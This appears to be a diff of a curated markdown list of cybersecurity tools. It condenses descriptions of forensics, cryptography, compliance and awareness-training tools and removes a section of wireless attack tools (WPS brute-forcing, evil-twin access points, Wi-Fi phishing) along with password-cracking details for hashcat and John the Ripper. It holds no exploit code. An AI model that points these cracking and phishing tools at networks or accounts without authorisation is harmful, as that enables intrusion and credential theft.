-- 📊 **[Plaso / log2timeline](https://github.com/log2timeline/plaso)** - Super-timeline engine that extracts timestamps from dozens of sources including event logs, registry, filesystem, browser, and prefetch, unifying them into a single chronological timeline for reconstructing incident sequences. With 1,500+ GitHub stars, it serves as the data ingestion layer for Timesketch and other timeline analysis workflows.
-- ✏️ **[Timesketch](https://github.com/google/timesketch)** - Open-source collaborative forensic timeline analysis tool where analysts and collaborators organize timelines in "sketches," annotating raw data with rich comments, tags, and stars. Version 20260630 is available on PyPI with SHA-256 and BLAKE2b checksums for verified deployment. Originally developed at Google but not an official Google product, it enables simultaneous multi-analyst investigation of the same timeline data.
-- 🧪 **[TheHive](https://github.com/TheHive-Project/TheHive)** - Scalable security incident response platform with Docker images available through StrangeBee, with version 5.6.3-1 as the most recent stable tag. Integrates with Cortex analyzers for automated observable enrichment and MISP for threat intelligence sharing, providing case management, task tracking, and collaborative incident handling.
-- 🎯 **[Cortex](https://github.com/TheHive-Project/Cortex)** - Observable analysis and active response engine that pairs with TheHive for automated enrichment of IP addresses, domains, file hashes, and other indicators during incident response. Note: The "Cortex" at github.com/hurttlocker/cortex is an unrelated AI agent memory layer project and not the incident response Cortex analyzer platform.
-- 🛡️ **[MISP](https://www.misp-project.org/)** - Open-source threat intelligence sharing platform for structured IOC and TTP exchange during incident response, with version 2.5.39 (June 2026) delivering a new dashboard experience, analyst-focused widgets, stronger STIX interoperability via misp-stix 2026.6.1, and security fixes. Version 2.4.202 and 2.5.4 added analyst data enhancements and operational stability improvements.
-- 📤 **[Cyber Triage](https://www.cybertriage.com/)** - Automated incident response tool for rapid triage of Windows endpoints, scoring threat indicators and identifying compromised hosts for prioritization. Rated 3.9/5 overall with strongest scores in deployment and usability (4.5/5), suited for organizations needing quick assessment without full forensic tooling deployment.
-- 💿 **[Autopsy](https://github.com/sleuthkit/autopsy)** - Open-source disk forensics platform providing a complete GUI for analyzing E01, raw, and VHD disk images with modules for file carving, keyword search, timeline generation, hash matching, web artifacts, and email analysis. Positioned as the open-source alternative to EnCase and FTK for full disk forensic investigations.
-- 🎯 **[Magnet AXIOM Cyber](https://www.magnetforensics.com/)** - DFIR platform for investigating cyber incidents across endpoints and cloud environments, supporting Windows, macOS, and Linux with cloud deployment on AWS and Azure. Features remote data collection from off-network endpoints, data visualization showing artifact connections, and VirusTotal integration for threat scoring . Supports mobile data through Magnet Verakey and other ecosystem tools.
-- 🔬 **[EnCase](https://www.opentext.com/products/encase-forensic)** - Enterprise and law enforcement forensic suite for court-admissible evidence handling with structured workflows, supporting Mac, Windows, and Linux investigation, Verakey mobile data extraction, remote data collection, optical character recognition for text extraction from images and PDFs, and AI/ML-powered content identification . Deployed on-premises or as managed solution for controlled environments.
-
----
-
-
-## Wireless Attacks
-
-- 📡 [**Aircrack-ng**](https://github.com/aircrack-ng/aircrack-ng) - WiFi cracking suite
-- 🛠️ [**Reaver**](https://github.com/t6x/reaver-wps-fork) - WPS attack tool
-- 🧑‍💻 [**Fern WiFi Cracker**](https://github.com/savio-code/fern-wifi-cracker) - Wireless network auditing tool
-- 🔓 [**Wifite**](https://github.com/derv82/wifite) - Automated wireless attack tool
-- 🛡️ [**Kismet**](https://kismetwireless.net/) - Wireless network detector & sniffer
-- 🌐 [**MDK3**](https://github.com/aircrack-ng/mdk3) - Wireless network attack tool
-- 🎯 [**PixieWPS**](https://github.com/wiire/aircrack-ng) - WPS offline attack tool
-- 🧠 [**WPA2 Wordlist Generator**](https://github.com/edenhill/wpa2-wordlist-generator) - Generate custom WPA2 wordlists
-- 🕵️‍♂️ [**Bully**](https://github.com/aanarchyy/bully) - WPS attack tool for brute-forcing
-- 🔄 [**Evil Twin**](https://github.com/derv82/evil-twin) - Create fake AP for capturing handshakes
-- 🚀 [**WiFi-Pumpkin**](https://github.com/P0cL4bs/WiFi-Pumpkin) - Man-in-the-middle framework for Wi-Fi networks
-- 🧩 [**Airgeddon**](https://github.com/v1s1t0r1sh3r3/airgeddon) - Multi-use bash script for wireless auditing
-- 🧑‍💻 [**Ghost Phisher**](https://github.com/sundowndev/ghost-phisher) - Wireless network attack tool for phishing
-- 🧑‍🔧 [**NoCatSplash**](https://github.com/no-such-project/NoCatSplash) - Captive portal for Wi-Fi networks
-- 🦠 [**Wifiphisher**](https://github.com/wifiphisher/wifiphisher) - Phishing tool for Wi-Fi networks
-- 📡 [**WLANPi**](https://github.com/wlanpi/wlanpi) - Wireless attack platform for pen-testers
-- 🛠️ [**Cowpatty**](https://github.com/wiire/cowpatty) - Tool for offline WPA2 cracking
-- 🌐 [**Scapy**](https://github.com/secdev/scapy) - Python tool for packet manipulation and analysis
-- 📶 [**NetStumbler**](http://www.netstumbler.com/) - Wi-Fi scanner for Windows
-- 🔒 [**Wi-Fi Pineapple**](https://github.com/securestate/wifipineapple) - Wireless attack platform by Hak5
-
----
-
-
-## Forensics Tools
-
-- 🧑‍💻 [**Autopsy**](https://www.autopsy.com/) - Digital forensics platform for analyzing hard drives and smartphones.
-- 🧠 [**Volatility**](https://www.volatilityfoundation.org/) - Memory forensics framework for analyzing RAM dumps.
-- 🗂️ [**Binwalk**](https://github.com/ReFirmLabs/binwalk) - Firmware analysis tool for extracting embedded files.
-- 🔍 [**Sleuth Kit (TSK)**](https://www.sleuthkit.org/sleuthkit/) - Command-line tools for disk image investigation.
-- 🧑‍💻 [**ExifTool**](https://exiftool.org/) - Metadata extractor for images, videos, and documents.
-- 🗃️ [**TestDisk**](https://www.cgsecurity.org/wiki/TestDisk) - Disk recovery tool to restore lost partitions.
-- 🔄 [**PhotoRec**](https://www.cgsecurity.org/wiki/PhotoRec) - File recovery software for deleted files from disks.
-- 🧑‍💻 [**Foremost**](https://foremost.sourceforge.net/) - File carving tool for data recovery based on headers.
-- 🔑 [**Hashdeep**](https://github.com/jessek/hashdeep) - File hashing tool with recursive hashing & audit mode.
-- 🧑‍💻 [**Bulk Extractor**](https://github.com/simsong/bulk_extractor) - Extracts email, URLs, and other artifacts from raw data.
-- 🗄️ [**Digital Forensics Framework (DFF)**](https://github.com/arxsys/dff) - Open-source platform for digital forensics.
-- 🧑‍💻 [**Xplico**](https://www.xplico.org/) - Network forensics tool to reconstruct network sessions.
-- 🧑‍💻 [**NetworkMiner**](https://www.netresec.com/?page=NetworkMiner) - Passive network packet analyzer for network forensics.
-- 🧑‍💻 [**Pdf-parser**](https://blog.didierstevens.com/programs/pdf-tools/) - Analyze and extract content from PDF files.
-- 🧑‍💻 [**RegRipper**](https://github.com/keydet89/RegRipper3.0) - Windows registry analysis tool.
-- 🧑‍💻 [**PEView**](https://www.aldeid.com/wiki/PEview) - Portable executable (PE) file viewer for malware analysis.
-- 🧑‍💻 [**YARA**](https://github.com/VirusTotal/yara) - Malware pattern-matching tool used by researchers.
-- 🧑‍💻 [**HxD**](https://mh-nexus.de/en/hxd/) - Hex editor for raw disk editing and analysis.
-- 🧑‍💻 [**FTK Imager**](https://accessdata.com/products-services/ftk-imager) - Disk imaging and evidence preview tool.
-- 🧑‍💻 [**Capstone**](https://www.capstone-engine.org/) - Disassembly framework for binary analysis.
-
+- 🦖 **[Velociraptor](https://github.com/Velocidex/velociraptor)** - Open-source DFIR platform for remote endpoint monitoring, forensic artifact collection, threat hunting, and incident investigation.
+- 🔬 **[Volatility 3](https://github.com/volatilityfoundation/volatility3)** - Memory forensics framework for analyzing RAM dumps, detecting malware, and investigating suspicious processes.
+- 🧰 **[KAPE (Kroll Artifact Parser and Extractor)](https://www.kroll.com/kape)** - Windows forensic triage tool for rapidly collecting and analyzing system artifacts, event logs, and registry data.
+- 💾 **[AVML](https://github.com/microsoft/avml)** - Lightweight Linux memory acquisition tool for capturing RAM during digital forensic investigations.
+- 🐧 **[LiME](https://github.com/504ensicsLabs/LiME)** - Linux kernel module for acquiring volatile memory for forensic analysis.
+- 🔍 **[GRR Rapid Response](https://github.com/google/grr)** - Remote incident response framework for endpoint investigation, file collection, process analysis, and forensic monitoring.
+- 📊 **[Plaso / log2timeline](https://github.com/log2timeline/plaso)** - Forensic timeline generation tool that extracts timestamps from system logs, browsers, filesystems, and registry artifacts.
+- ✏️ **[Timesketch](https://github.com/google/timesketch)** - Collaborative forensic timeline analysis platform for organizing, annotating, and investigating security events.
+- 🧪 **[TheHive](https://github.com/TheHive-Project/TheHive)** - Open-source security incident response platform for case management, alert tracking, and collaborative investigations.
+- 🎯 **[Cortex](https://github.com/TheHive-Project/Cortex)** - Automated analysis engine for enriching IP addresses, domains, file hashes, and other threat indicators.
+- 🛡️ **[MISP](https://www.misp-project.org/)** - Threat intelligence sharing platform for exchanging indicators of compromise (IOCs) and threat information.
+- 📤 **[Cyber Triage](https://www.cybertriage.com/)** - Automated incident response tool for investigating Windows endpoints and identifying suspicious activity.
+- 💿 **[Autopsy](https://github.com/sleuthkit/autopsy)** - Open-source digital forensics platform for disk analysis, file recovery, timeline creation, and evidence investigation.
+- 🎯 **[Magnet AXIOM Cyber](https://www.magnetforensics.com/)** - DFIR platform for collecting and analyzing digital evidence across endpoints, cloud environments, and mobile devices.
+- 🔬 **[EnCase](https://www.opentext.com/products/encase-forensic)** - Enterprise digital forensics suite for evidence collection, disk analysis, investigation, and forensic reporting.
+  
 ---
 
 
 ## Cryptography & Encryption
 
-- 🔐 **[age](https://github.com/FiloSottile/age)** - A simple, modern and secure file encryption tool, format, and Go library with small explicit keys, no config options, and UNIX-style composability. Supports X25519 recipients, SSH keys, passphrase encryption with auto-generated secure passphrases, and hybrid post-quantum keys via the `-pq` flag for protection against future quantum computer attacks.
-- 🏗️ **[OpenXPKI](https://www.openxpki.org/)** - Enterprise-grade open-source PKI/trustcenter solution written in Perl, supporting CA rollover, multiple PKI realms in a single installation, hardware security modules (nCipher nShield, SafeNet Luna), threshold secret sharing, database backends including Oracle, SCEP for embedded device certificate enrollment, REST/SOAP interfaces, and a workflow engine for custom PKI processes.
-- 🛡️ **[Dogtag Certificate System](https://www.dogtagpki.org/)** - Robust, scalable enterprise PKI solution managing the complete digital certificate lifecycle including creation, storage, distribution, and revocation. Features extreme flexibility in certificate profiles, workflows, and policies, with HSM integration via PKCS #11, multi-factor authentication, detailed audit logging, X.509/LDAP/PKCS #11 standards compliance, and multi-platform support.
-- 🧰 **[Step CLI](https://smallstep.com/cli/)** - Easy-to-use CLI tool for building, operating, and automating PKI systems. Provides `step certificate` for X.509 operations including creation, revocation, validation, linting, and trust store installation; `step ca` for ACMEv2-compliant CA administration; `step crypto` for JWTs, JWS, JWE, TOTP, NaCl, and KDFs (scrypt, bcrypt, argon2); and `step ssh` for SSH certificate management. Integrates with HSM/TPM/YubiKey through the step-kms-plugin.
-- 🔒 **[GnuPG (GPG)](https://gnupg.org/)** - Complete OpenPGP implementation for digital encryption and signing services. GnuPG 2.x supports modern encryption algorithms including Kyber keys implemented as composite ECC keys (PQ/T hybrid) for post-quantum resistance. Features complete key management including export, import, list-keys with fingerprints, delete-key, export-secret-subkeys (with the option to render primary key useless), and `--export-ssh-key` for OpenSSH format conversion. Common operations include `gpg -se -r Bob file` for sign-and-encrypt, `gpg --clear-sign file` for cleartext signatures, and `gpg --verify sigfile` for detached signature verification.
-- 🔓 **[OpenSSL](https://www.openssl.org/)** - The de facto standard cryptographic toolkit providing a comprehensive command-line interface for symmetric ciphers (AES-128/192/256, ARIA, Blowfish, Camellia, CAST5, ChaCha20, DES/3DES, IDEA, RC2/4/5, SEED, SM4), message digest commands (BLAKE2, MD5, SHA-1, SHA-2, SHA-3, SHAKE, SM3), X.509 certificate verification and management, and Base64 encoding. Supports multiple cipher modes including CBC, CFB, CTR, ECB, and OFB for each algorithm.
-- 💿 **[Tomb](https://www.tomb.dyne.org/)** - Free and easy-to-operate desktop application for strong encryption of personal files using dm-crypt/cryptsetup with the aes-xts-plain64 cipher. Operates as a "locked folder" that can be transported and hidden in filesystems, requiring both a keyfile and a password to open. Keys can be kept separate (tomb on harddisk, key on USB stick), with steganography support for hiding keys inside JPEG/WAV files, bind hooks for automatic directory mounting, and post hooks for running commands on open/close.
-- 🎨 **[GTKCrypto](https://github.com/paolostivanin/GTKCrypto)** - GTK+ application for encrypting and signing files or text, supporting AES, Twofish, Serpent, and Camellia cipher algorithms with 256-bit keys in CBC or CTR mode. Also computes and compares MD5, SHA-1, SHA-2, SHA-3, GOST, and Whirlpool hashes for file integrity verification.
-- 🔬 **[Quinto](https://pypi.org/project/quinto/)** - CLI tool that automates hash cracking by identifying hash types using prefix matching, name-that-hash, and hashid, then orchestrating hashcat and John the Ripper through a sequence of attacks: wordlist → wordlist + rules → masks → EFF diceware passphrases. Handles password-protected files (.zip, .pdf, Office docs) by extracting hashes with John's `*2john` tools first, with session state saving for resume capability.
-- 🧪 **[Hashcat](https://hashcat.net/)** - Advanced password recovery tool and the world's fastest CPU-based password cracker, supporting over 300 hash types including MD5 (`-m 0`), SHA-1 (`-m 100`), and SHA-256 (`-m 1400`). GPU-accelerated for massive throughput, widely used in CTF competitions and authorized penetration testing for credential recovery.
-- 🔨 **[John the Ripper](https://www.openwall.com/john/)** - Open-source password security auditing and recovery tool, handling hash formats that hashcat doesn't support and extracting hashes from protected files via `*2john` utilities. Includes `gpg2john` for converting GPG files to crackable format, with CPU performance tested at 1,120-1,508 MH/s for MD5 depending on configuration.
-- 🧅 **[CyberChef](https://gchq.github.io/CyberChef/)** - The "Cyber Swiss Army Knife" web application from GCHQ for encryption, encoding, compression, and data analysis. Provides a drag-and-drop interface for chaining operations including Base64, AES, RSA, hashing, and classical ciphers, with 36,000+ GitHub stars.
-- 📚 **[Cryptii](https://cryptii.com/)** - Web-based modular conversion, encoding, and encryption tool supporting classical ciphers (Caesar, Vigenère, substitution, transposition), modern ciphers (AES, RSA), and various encoding schemes.
-- 🔍 **[Dcode](https://www.dcode.fr/)** - Online cipher and code identification/decoding tool with extensive support for classical ciphers, modern cryptographic challenges, and CTF-oriented encoding analysis.
+- 🔐 **[age](https://github.com/FiloSottile/age)** - Modern file encryption tool supporting public-key, passphrase, and post-quantum encryption.
+- 🏗️ **[OpenXPKI](https://www.openxpki.org/)** - Enterprise PKI platform for certificate management, authentication, and secure trust infrastructure.
+- 🛡️ **[Dogtag Certificate System](https://www.dogtagpki.org/)** - Open-source PKI solution for managing digital certificates, authentication, and certificate revocation.
+- 🧰 **[Step CLI](https://smallstep.com/cli/)** - Command-line toolkit for managing certificates, private keys, SSH authentication, and PKI automation.
+- 🔒 **[GnuPG (GPG)](https://gnupg.org/)** - Open-source encryption and digital signature tool supporting OpenPGP and secure key management.
+- 🔓 **[OpenSSL](https://www.openssl.org/)** - Cryptographic toolkit for encryption, hashing, certificate management, and TLS operations.
+- 💿 **[Tomb](https://www.tomb.dyne.org/)** - Linux encryption tool for creating password-protected, portable encrypted storage containers.
+- 🎨 **[GTKCrypto](https://github.com/paolostivanin/GTKCrypto)** - Desktop application for file encryption, digital signing, and hash verification.
+- 🔬 **[Quinto](https://pypi.org/project/quinto/)** - CLI tool that automates password hash identification and recovery workflows.
+- 🧪 **[Hashcat](https://hashcat.net/)** - GPU-accelerated password recovery tool supporting hundreds of hashing algorithms.
+- 🔨 **[John the Ripper](https://www.openwall.com/john/)** - Password auditing and recovery tool supporting numerous hash formats and protected files.
+- 🧅 **[CyberChef](https://gchq.github.io/CyberChef/)** - Web-based toolkit for encryption, encoding, decoding, hashing, and data analysis.
+- 📚 **[Cryptii](https://cryptii.com/)** - Online tool for encoding, decoding, encryption, and classical cipher transformations.
+- 🔍 **[dCode](https://www.dcode.fr/)** - Online cryptography toolkit for cipher identification, decoding, and cryptographic challenges.
 
 ---
 
@@ -1204,29 +1148,18 @@ The [Cybersecurity Bootcamp](https://www.academy.evolvesecurity.com/cybersecurit
 
 ## Compliance & Auditing
 
-- 🛡️ **[OpenSCAP](https://www.open-scap.org/)** - The reference implementation of the SCAP (Security Content Automation Protocol) standard, NIST-certified and built into RHEL and derivatives. Evaluates OVAL vulnerability definitions and XCCDF benchmark profiles including CIS, PCI-DSS, STIG, and USGCB, with HTML and XML report generation. Supports remote scanning via `oscap-ssh` without installing agents, and optional auto-remediation through the `--remediate` flag. In FABRIC testbed experiments, OpenSCAP compliance rates improved from 39.73% to 71.82% after hardening.
-
-- 🔍 **[Lynis](https://cisofy.com/lynis/)** - Open-source security auditing and hardening tool for Linux and Unix systems with 200+ individual tests and a hardening index score (0-100). Excels at quick, repeatable configuration audits covering kernel, services, authentication, and filesystem checks, validating both CIS, NIST, and NSA hardening specifications. In FABRIC experiments, Lynis baseline scores of 63.08 improved to 64.92 post-hardening, with runtime efficiency making it ideal for rapid iterative audits.
-
-- 🏢 **[CIS-CAT Pro](https://www.cisecurity.org/cybersecurity-tools/cis-cat-pro/)** - Official CIS Benchmark assessment tool providing automated verification across 80+ benchmarks covering nearly all operating systems. Proprietary Java-based cross-platform application requiring Java Runtime Environment (JRE 6, 7, or 8), generating pass/fail/error/unknown/not-checked scores with detailed scan reports. Integrated into Wazuh agents via the CIS-CAT wodle module, enabling scheduled compliance scans with configurable intervals, timeout settings, and profile selection.
-
-- 📊 **[Wazuh SCA (Security Configuration Assessment)](https://wazuh.com/)** - Built-in compliance assessment module within the Wazuh SIEM platform, performing policy monitoring and configuration checks against CIS Benchmarks and custom security policies. CIS-CAT integration extends Wazuh agents with full CIS Benchmark assessment capabilities, sending scan results as alerts to the Wazuh manager for correlation and visualization. Enables continuous compliance monitoring with daily automated scans and fleet-wide visibility across heterogeneous environments.
-
-- 🎯 **[Chef InSpec](https://inspec.io/)** - Open-source testing framework for infrastructure compliance, with the `auditd` resource for testing audit rules against system configurations. Integrated into Chef Automate for centralized compliance reporting, with the `opsworks-audit` cookbook orchestrating DevSec SSH Baseline profile scans. Supports custom compliance profiles, automated remediation, and deployment pipeline integration, with InSpec gem version 1.24.0+ required for Chef Automate 1.x compatibility.
-
-- 📜 **[OpenSCAP Workbench](https://www.open-scap.org/tools/openscap-workbench/)** - GUI for OpenSCAP that allows browsing XCCDF profiles, running scans, and generating reports without command-line interaction. Simplifies compliance assessment for administrators who prefer visual workflows while maintaining the same SCAP-compliant engine as the `oscap` CLI.
-
-- 🐧 **[Ubuntu Security Guide (USG)](https://documentation.ubuntu.com/security/compliance/usg/)** - Canonical's built-in compliance tooling for Ubuntu systems, providing CIS Benchmark profiles at Level 1 and Level 2 for both workstation and server configurations. Audits systems using `sudo usg audit cis_level1_server` with HTML and XML report generation at `/var/lib/usg/`, and supports profile customization to remove unnecessary rules or tailor options to specific environments.
-
-- 🔧 **[AIDE (Advanced Intrusion Detection Environment)](https://aide.github.io/)** - File integrity monitoring tool that creates cryptographic checksums of system files and detects unauthorized modifications, complementing compliance scanning by verifying that hardened configurations remain unchanged. Used alongside Lynis and OpenSCAP in multi-tool compliance aggregation frameworks to provide comprehensive coverage across configuration auditing, compliance validation, and integrity monitoring.
-
-- 📈 **[FABRIC Unified Compliance Aggregator (UCA)](https://arxiv.org/abs/2601.00909)** - Academic framework that normalizes heterogeneous compliance outputs from Lynis, OpenSCAP, and AIDE into a unified scoring system using weighted metrics (0.4 for Lynis, 0.4 for OpenSCAP, 0.2 for AIDE). Demonstrates that aggregating complementary tools yields clearer, more interpretable security assessments than analyzing individual tools in isolation, validated across 108 audits on Ubuntu nodes at varying hardening levels.
-
-- 🚀 **[cis-host](https://pypi.org/project/ohbs-host/)** - PyPI-distributed CIS Benchmark scanner and remediator with per-host HTML reports featuring traffic-light scoring (green ≥ 90, amber ≥ 70, red otherwise) and a weighted Hardening Index that prioritizes high-risk rule failures. Supports fleet scanning with aggregate dashboards, drift detection comparing scan results over time, and CI-friendly audit mode that exits non-zero when compliance thresholds are not met.
-
-- 🧪 **[Hardenix](https://github.com/murat-akpinar/hardenix)** - OpenSCAP-powered Linux hardening CLI that combines compliance scanning with Lynis second-opinion audits and OVAL-based CVE detection in a single workflow. Features a dead-man switch for safe remote hardening (`--deadman 10` auto-reverts unless confirmed), dry-run preview, and YAML-based profiles with distro-specific configuration . CI gate mode uses `--min-score 90` to block deployments when compliance falls below threshold.
-
-- 📋 **[Pavois](https://github.com/stephrobert/pavois)** - Effective Linux compliance and hardening tool over CINC/InSpec producing A-E grades with multi-standard mappings including CIS, ANSSI BP-028, NIST, PCI-DSS, and STIG. Generates tamper-evident evidence bundles with SLSA build provenance and OpenSSF Scorecard verification, supporting `cosign sign-blob` or `gpg --detach-sign` for auditor-opposable attestation. The `diff` command produces campaign reports with transition matrices showing failed→passed transitions, regressions, and grade deltas for audit evidence.
+- 🛡️ **[OpenSCAP](https://www.open-scap.org/)** - Open-source compliance scanning tool for auditing systems against CIS, PCI-DSS, STIG, and NIST security benchmarks.
+- 🔍 **[Lynis](https://cisofy.com/lynis/)** - Linux and Unix security auditing tool for identifying vulnerabilities, misconfigurations, and hardening opportunities.
+- 🏢 **[CIS-CAT Pro](https://www.cisecurity.org/cybersecurity-tools/cis-cat-pro/)** - Official CIS tool for automated security assessments against CIS Benchmarks.
+- 📊 **[Wazuh SCA](https://wazuh.com/)** - Security configuration assessment module for continuous compliance monitoring and policy auditing.
+- 🎯 **[Chef InSpec](https://inspec.io/)** - Infrastructure compliance testing framework for validating security configurations and enforcing policies.
+- 📜 **[OpenSCAP Workbench](https://www.open-scap.org/tools/openscap-workbench/)** - Graphical interface for running OpenSCAP compliance scans and generating security reports.
+- 🐧 **[Ubuntu Security Guide (USG)](https://documentation.ubuntu.com/security/compliance/usg/)** - Ubuntu compliance tool for auditing and applying CIS and DISA-STIG security profiles.
+- 🔧 **[AIDE](https://aide.github.io/)** - File integrity monitoring tool that detects unauthorized changes to system files using cryptographic checksums.
+- 📈 **[FABRIC Unified Compliance Aggregator (UCA)](https://arxiv.org/abs/2601.00909)** - Research framework combining compliance results from Lynis, OpenSCAP, and AIDE into unified security assessments.
+- 🚀 **[cis-host](https://pypi.org/project/ohbs-host/)** - CIS Benchmark scanner and hardening tool offering compliance reports, scoring, and configuration drift detection.
+- 🧪 **[Hardenix](https://github.com/murat-akpinar/hardenix)** - Linux hardening CLI combining OpenSCAP scans, Lynis audits, and vulnerability detection.
+- 📋 **[Pavois](https://github.com/stephrobert/pavois)** - Linux compliance and hardening tool supporting CIS, NIST, PCI-DSS, STIG, and ANSSI security standards.
 
 ---
 
@@ -1254,24 +1187,24 @@ The [Cybersecurity Bootcamp](https://www.academy.evolvesecurity.com/cybersecurit
 
 ## Security Awareness & Training
 
-- 🛡️ **[KnowBe4](https://www.knowbe4.com/)** - The market leader in security awareness training with the broadest attack vector coverage in a single platform, spanning phishing links, attachments, data entry pages, spear phishing, QR codes, callback phishing, and reply-to tests. AIDA Orchestration is KnowBe4's fully autonomous human risk management agent, continuously evaluating individual user risk to determine who to test, which vectors to use, and what training to assign. SecurityCoach integration delivers instant training on missed social engineering indicators, while Smart Groups automatically enroll users who fail simulations into targeted remedial training. Over 60 built-in reporting metrics with ML-enhanced analytics and executive-ready summaries give security leaders detailed visibility into program effectiveness. G2 data shows 66% mid-market adoption and strong performance for phishing simulation accuracy and adaptive training content.
-- 🎯 **[Hoxhunt](https://hoxhunt.com/)** - Adaptive phishing simulation and awareness platform delivering training through email, Slack, and Teams with simulations sent approximately every ten days per employee. Difficulty adapts automatically based on individual performance, while positive reinforcement through points, streaks, and leaderboards rewards reporting rather than penalizing failures. Deepfake simulations, SMS/smishing, callback phishing, and vishing scenarios are included. Hoxhunt draws on over 50 million phishing simulations and real reported threats across 125 countries, providing industry-level benchmarks. Highest enterprise adoption (74%) among major platforms per G2 data, with inbox-based delivery keeping training seamless for employees.
-- 📊 **[SoSafe](https://sosafe-awareness.com/)** - German security awareness platform with multilingual microlearning modules designed for all roles, earning high praise for making training interactive and enjoyable. Keeps users engaged with short, frequent lessons backed by multilingual support, with 51% mid-market adoption per G2 data. SoSafe is consistently recognized as a leading provider for phishing training, credential theft, and insider threats, with adaptive content and real-time feedback designed to build lasting awareness rather than just checking compliance boxes.
-- 🦅 **[Arctic Wolf Managed Security Awareness](https://arcticwolf.com/)** - Managed awareness platform delivering regular, customizable training modules and phishing simulations with inbox-based delivery. Leads mid-market adoption at 77% per G2 data, making it a strong fit for organizations already using Arctic Wolf's MDR services. Detailed reporting and analytics track participation and progress, focusing on measured behavioral change to address risks related to human error, phishing, social engineering, and credential compromise.
-- 🎭 **[Proofpoint Security Awareness](https://www.proofpoint.com/)** - Enterprise-grade awareness platform with threat intelligence-fed phishing simulations and large-scale campaign management. Proofpoint stands out for its easy campaign scheduling and extensive phishing simulation options, simulating emerging threats using real-world templates. Available in email and SMS vectors with PhishAlarm and PhishAlarm Analyzer for reporting integration.
-- 🧪 **[NINJIO](https://ninjio.com/)** - Simulated phishing program built around seven emotional triggers including urgency, obedience, and curiosity, with each simulation tagged by the primary emotion being exploited. NINJIO PHISH3D uses an individual's Emotional Susceptibility Profile to shape both simulation targeting and personalized security coaching. The Sensei AI Phishing Template Generator expands phishing and vishing scenarios to keep campaigns unpredictable, while NINJIO ALERT provides one-click reporting with AI threat analysis classifying reported emails for SOC review.
-- 🔬 **[Adaptive Security](https://www.adaptivesecurity.com/)** - Multi-channel, AI-native simulation platform covering email, SMS, voice calls, voicemail, and deepfake video, with scenarios personalized using OSINT drawn from the organization's digital footprint. Executive deepfakes impersonate senior leaders to test responses to high-pressure obedience scenarios. Adaptive unifies security awareness training, agentic email security, and AI governance to secure every attack surface where work happens.
-- 🧰 **[Keepnet](https://keepnetlabs.com/)** - Secure behaviour management platform providing multi-channel phishing simulations beyond email including SMS, voice, QR, callback, MFA, and deepfake attacks, supported by AI agents for campaign creation and automation. Combines phishing simulation with hyper-personalized security awareness training, phishing reporting across email/SMS/phone, automated analysis and response, and behaviour analytics. Pegasus Airlines achieved significant phishing risk reduction and a robust security culture by prioritizing measurable behavior change over compliance-based training.
-- 📚 **[SANS Security Awareness](https://www.sans.org/security-awareness-training/)** - Structured awareness training with modules covering phishing, social engineering, password protection, and secure data handling. Interactive learning content, assessments, and simulated attack exercises raise awareness about information security risks, with progress tracking and compliance reporting supporting ongoing reinforcement of security policies. SANS is also the gold standard for hands-on technical training, with courses like SEC504: Hacker Tools, Techniques, and Incident Handling (GCIH) and SEC560: Enterprise Penetration Testing (GPEN) available globally at $8,900 USD and €8,230 EUR respectively.
-- 🎓 **[TryHackMe](https://tryhackme.com/)** - Beginner-friendly hands-on platform with guided labs, mini-games, and virtual machines for learning networking, web hacking, Linux, and Red Team basics. Follow-along exercises load virtual machines with specific example programs where you either hack or defend by following steps and hints. The Cybersecurity 101 path provides a roadmap from beginner principles to more advanced topics at $16.99/month or $126/year. Free plan available, with hundreds of free rooms dedicated to log analysis, cyber defense, and network fundamentals.
-- 🏔️ **[Hack The Box](https://www.hackthebox.com/)** - Real-world penetration testing labs with Active Directory attacks, privilege escalation, and real vulnerabilities. The Academy provides structured learning modules with challenging practices that force thinking outside the box. HTB can feel overwhelming for complete beginners as it occasionally assumes prior knowledge of concepts or terminology. Sherlocks category offers dedicated defensive security challenges alongside free foundational modules. Self-paced learning rated 5.0/5, gamification 4.86/5, and value for money 4.8/5.
-- 🕸️ **[PortSwigger Web Security Academy](https://portswigger.net/web-security)** - The best free resource for learning web hacking, with labs covering SQL injection, XSS, CSRF, authentication bypass, and all OWASP Top 10 categories. Maintained by the creators of Burp Suite, providing the most up-to-date web security training available.
-- 🐧 **[OverTheWire](https://overthewire.org/)** - Learn Linux hacking fundamentals through a series of wargames covering bash, file permissions, and exploitation basics. Ideal for beginners building command-line proficiency and understanding Linux security concepts.
-- 🏁 **[PicoCTF](https://picoctf.org/)** - CTF platform made by security experts for learning cryptography, reverse engineering, and web exploitation through progressively challenging puzzles.
-- 🛡️ **[CyberDefenders](https://cyberdefenders.org/)** - Blue Team focused labs for incident response, malware analysis, and threat hunting. The BlueYard section features dozens of free, tiered labs allowing analysis of real artifact files including memory dumps, PCAP files, and event logs locally.
-- 🔍 **[Blue Team Labs Online (BTLO)](https://blueteamlabs.online/)** - SOC operations and defensive security training by Security Blue Team, offering a free tier with real-world defensive challenges and operational attack scenarios.
-- 📡 **[RangeForce Community](https://www.rangeforce.com/)** - Simulated SOC environments using industry-standard tools including Splunk, Wireshark, and Suricata. Free interactive cloud-based community modules for learning and applying fundamental defensive skills step-by-step.
-- 🎯 **[LetsDefend](https://letsdefend.io/)** - Simulated SOC environment for learning SIEM tools, alert analysis, and real attack scenarios. Provides practical experience in the workflows and tools used by security operations center analysts.
+- 🛡️ **[KnowBe4](https://www.knowbe4.com/)** - Security awareness platform offering phishing simulations, adaptive training, automated risk management, and detailed reporting.
+- 🎯 **[Hoxhunt](https://hoxhunt.com/)** - Adaptive phishing training across email, Slack, and Teams, with gamification and simulations covering deepfakes, smishing, and vishing.
+- 📊 **[SoSafe](https://sosafe-awareness.com/)** - Multilingual security awareness platform featuring interactive microlearning, phishing simulations, and adaptive training.
+- 🦅 **[Arctic Wolf Managed Security Awareness](https://arcticwolf.com/)** - Managed security training with customizable learning modules, phishing simulations, and behavioral analytics.
+- 🎭 **[Proofpoint Security Awareness](https://www.proofpoint.com/)** - Enterprise awareness platform providing threat-informed phishing simulations, campaign management, and email/SMS reporting.
+- 🧪 **[NINJIO](https://ninjio.com/)** - Phishing simulation and personalized coaching platform using behavioral insights, AI-generated scenarios, and automated email analysis.
+- 🔬 **[Adaptive Security](https://www.adaptivesecurity.com/)** - AI-powered platform simulating attacks across email, SMS, voice, voicemail, and deepfake video.
+- 🧰 **[Keepnet](https://keepnetlabs.com/)** - Security behavior platform combining multi-channel phishing simulations, awareness training, automated reporting, and behavior analytics.
+- 📚 **[SANS Security Awareness](https://www.sans.org/security-awareness-training/)** - Structured training covering phishing, social engineering, password security, and safe data handling, with assessments and progress tracking.
